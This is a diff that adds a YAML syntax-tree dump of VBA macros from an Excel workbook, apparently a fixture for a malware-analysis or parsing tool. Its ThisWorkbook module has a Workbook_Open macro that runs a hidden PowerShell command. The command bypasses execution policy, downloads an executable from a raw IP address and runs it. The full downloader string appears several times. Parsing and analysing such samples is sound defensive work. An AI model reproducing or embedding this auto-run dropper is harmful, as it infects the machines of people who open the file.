@@ -1,0 +1,417 @@
+case: 2872142e625a14976128d49e5af9ffd5a623b8829539d85fdb82b1a4cbac729c
+modules:
+- path: scripts/xl/vbaProject.bin/Learn_more.cls
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"Learn more"'
+    - type: attribute
+      line: 2
+      name: VB_Base
+      value: '"0{00020820-0000-0000-C000-000000000046}"'
+    - type: attribute
+      line: 3
+      name: VB_GlobalNameSpace
+      value: 'False'
+    - type: attribute
+      line: 4
+      name: VB_Creatable
+      value: 'False'
+    - type: attribute
+      line: 5
+      name: VB_PredeclaredId
+      value: 'True'
+    - type: attribute
+      line: 6
+      name: VB_Exposed
+      value: 'False'
+    - type: attribute
+      line: 7
+      name: VB_TemplateDerived
+      value: 'False'
+    - type: attribute
+      line: 8
+      name: VB_Customizable
+      value: 'True'
+    diagnostics: []
+  expressions: []
+- path: scripts/xl/vbaProject.bin/ThisWorkbook.cls
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"ThisWorkbook"'
+    - type: attribute
+      line: 2
+      name: VB_Base
+      value: '"0{00020819-0000-0000-C000-000000000046}"'
+    - type: attribute
+      line: 3
+      name: VB_GlobalNameSpace
+      value: 'False'
+    - type: attribute
+      line: 4
+      name: VB_Creatable
+      value: 'False'
+    - type: attribute
+      line: 5
+      name: VB_PredeclaredId
+      value: 'True'
+    - type: attribute
+      line: 6
+      name: VB_Exposed
+      value: 'False'
+    - type: attribute
+      line: 7
+      name: VB_TemplateDerived
+      value: 'False'
+    - type: attribute
+      line: 8
+      name: VB_Customizable
+      value: 'True'
+    - type: procedure
+      procedure:
+        line: 9
+        end_line: 22
+        name: Workbook_Open
+        kind: sub
+        visibility: private
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 10
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: sCommand
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+            - name: sOutput
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 13
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: oWshShell
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Object
+              value: null
+            - name: oWshShellExec
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Object
+              value: null
+        - line: 14
+          kind:
+            type: assignment
+            target:
+              source: sCommand
+              kind:
+                type: identifier
+                name: sCommand
+            value:
+              source: '"powershell -WindowStyle hidden -executionpolicy bypass; $TempFile = [IO.Path]::GetTempFileName() | Rename-Item -NewName { $_ -replace ''tmp$'', ''exe'' } –PassThru; Invoke-WebRequest -Uri ""http://3.65.2.139/read/Otblasbjyd.exe"" -OutFile $TempFile; Start-Process $TempFile;'
+              kind:
+                type: literal
+                literal: string
+                value: powershell -WindowStyle hidden -executionpolicy bypass; $TempFile = [IO.Path]::GetTempFileName() | Rename-Item -NewName { $_ -replace 'tmp$', 'exe' } –PassThru; Invoke-WebRequest -Uri "http://3.65.2.139/read/Otblasbjyd.exe" -OutFile $TempFile; Start-Process $TempFile;
+            set: false
+            explicit_let: false
+        - line: 15
+          kind:
+            type: call
+            callee:
+              source: Debug.Print
+              kind:
+                type: member
+                target:
+                  source: Debug
+                  kind:
+                    type: identifier
+                    name: Debug
+                member: Print
+            args:
+            - source: sCommand
+              kind:
+                type: identifier
+                name: sCommand
+            explicit_call: false
+        - line: 16
+          kind:
+            type: assignment
+            target:
+              source: oWshShell
+              kind:
+                type: identifier
+                name: oWshShell
+            value:
+              source: CreateObject("WScript.Shell")
+              kind:
+                type: call
+                callee:
+                  source: CreateObject
+                  kind:
+                    type: identifier
+                    name: CreateObject
+                args:
+                - name: null
+                  value:
+                    source: '"WScript.Shell"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: WScript.Shell
+            set: true
+            explicit_let: false
+        - line: 17
+          kind:
+            type: assignment
+            target:
+              source: oWshShellExec
+              kind:
+                type: identifier
+                name: oWshShellExec
+            value:
+              source: oWshShell.Exec(sCommand)
+              kind:
+                type: call
+                callee:
+                  source: oWshShell.Exec
+                  kind:
+                    type: member
+                    target:
+                      source: oWshShell
+                      kind:
+                        type: identifier
+                        name: oWshShell
+                    member: Exec
+                args:
+                - name: null
+                  value:
+                    source: sCommand
+                    kind:
+                      type: identifier
+                      name: sCommand
+            set: true
+            explicit_let: false
+        - line: 18
+          kind:
+            type: assignment
+            target:
+              source: sOutput
+              kind:
+                type: identifier
+                name: sOutput
+            value:
+              source: oWshShellExec.StdOut.ReadAll
+              kind:
+                type: member
+                target:
+                  source: oWshShellExec.StdOut
+                  kind:
+                    type: member
+                    target:
+                      source: oWshShellExec
+                      kind:
+                        type: identifier
+                        name: oWshShellExec
+                    member: StdOut
+                member: ReadAll
+            set: false
+            explicit_let: false
+        - line: 20
+          kind:
+            type: assignment
+            target:
+              source: oWshShellExec
+              kind:
+                type: identifier
+                name: oWshShellExec
+            value:
+              source: Nothing
+              kind:
+                type: literal
+                literal: nothing
+                value: Nothing
+            set: true
+            explicit_let: false
+        - line: 21
+          kind:
+            type: assignment
+            target:
+              source: oWshShell
+              kind:
+                type: identifier
+                name: oWshShell
+            value:
+              source: Nothing
+              kind:
+                type: literal
+                literal: nothing
+                value: Nothing
+            set: true
+            explicit_let: false
+    diagnostics: []
+  expressions:
+  - line: 14
+    context: assignment.target
+    expression:
+      source: sCommand
+      kind:
+        type: identifier
+        name: sCommand
+  - line: 14
+    context: assignment.value
+    expression:
+      source: '"powershell -WindowStyle hidden -executionpolicy bypass; $TempFile = [IO.Path]::GetTempFileName() | Rename-Item -NewName { $_ -replace ''tmp$'', ''exe'' } –PassThru; Invoke-WebRequest -Uri ""http://3.65.2.139/read/Otblasbjyd.exe"" -OutFile $TempFile; Start-Process $TempFile;'
+      kind:
+        type: literal
+        literal: string
+        value: powershell -WindowStyle hidden -executionpolicy bypass; $TempFile = [IO.Path]::GetTempFileName() | Rename-Item -NewName { $_ -replace 'tmp$', 'exe' } –PassThru; Invoke-WebRequest -Uri "http://3.65.2.139/read/Otblasbjyd.exe" -OutFile $TempFile; Start-Process $TempFile;
+  - line: 15
+    context: call.callee
+    expression:
+      source: Debug.Print
+      kind:
+        type: member
+        target:
+          source: Debug
+          kind:
+            type: identifier
+            name: Debug
+        member: Print
+  - line: 15
+    context: call.arg
+    expression:
+      source: sCommand
+      kind:
+        type: identifier
+        name: sCommand
+  - line: 16
+    context: assignment.target
+    expression:
+      source: oWshShell
+      kind:
+        type: identifier
+        name: oWshShell
+  - line: 16
+    context: assignment.value
+    expression:
+      source: CreateObject("WScript.Shell")
+      kind:
+        type: call
+        callee:
+          source: CreateObject
+          kind:
+            type: identifier
+            name: CreateObject
+        args:
+        - name: null
+          value:
+            source: '"WScript.Shell"'
+            kind:
+              type: literal
+              literal: string
+              value: WScript.Shell
+  - line: 17
+    context: assignment.target
+    expression:
+      source: oWshShellExec
+      kind:
+        type: identifier
+        name: oWshShellExec
+  - line: 17
+    context: assignment.value
+    expression:
+      source: oWshShell.Exec(sCommand)
+      kind:
+        type: call
+        callee:
+          source: oWshShell.Exec
+          kind:
+            type: member
+            target:
+              source: oWshShell
+              kind:
+                type: identifier
+                name: oWshShell
+            member: Exec
+        args:
+        - name: null
+          value:
+            source: sCommand
+            kind:
+              type: identifier
+              name: sCommand
+  - line: 18
+    context: assignment.target
+    expression:
+      source: sOutput
+      kind:
+        type: identifier
+        name: sOutput
+  - line: 18
+    context: assignment.value
+    expression:
+      source: oWshShellExec.StdOut.ReadAll
+      kind:
+        type: member
+        target:
+          source: oWshShellExec.StdOut
+          kind:
+            type: member
+            target:
+              source: oWshShellExec
+              kind:
+                type: identifier
+                name: oWshShellExec
+            member: StdOut
+        member: ReadAll
+  - line: 20
+    context: assignment.target
+    expression:
+      source: oWshShellExec
+      kind:
+        type: identifier
+        name: oWshShellExec
+  - line: 20
+    context: assignment.value
+    expression:
+      source: Nothing
+      kind:
+        type: literal
+        literal: nothing
+        value: Nothing
+  - line: 21
+    context: assignment.target
+    expression:
+      source: oWshShell
+      kind:
+        type: identifier
+        name: oWshShell
+  - line: 21
+    context: assignment.value
+    expression:
+      source: Nothing
+      kind:
+        type: literal
+        literal: nothing
+        value: Nothing
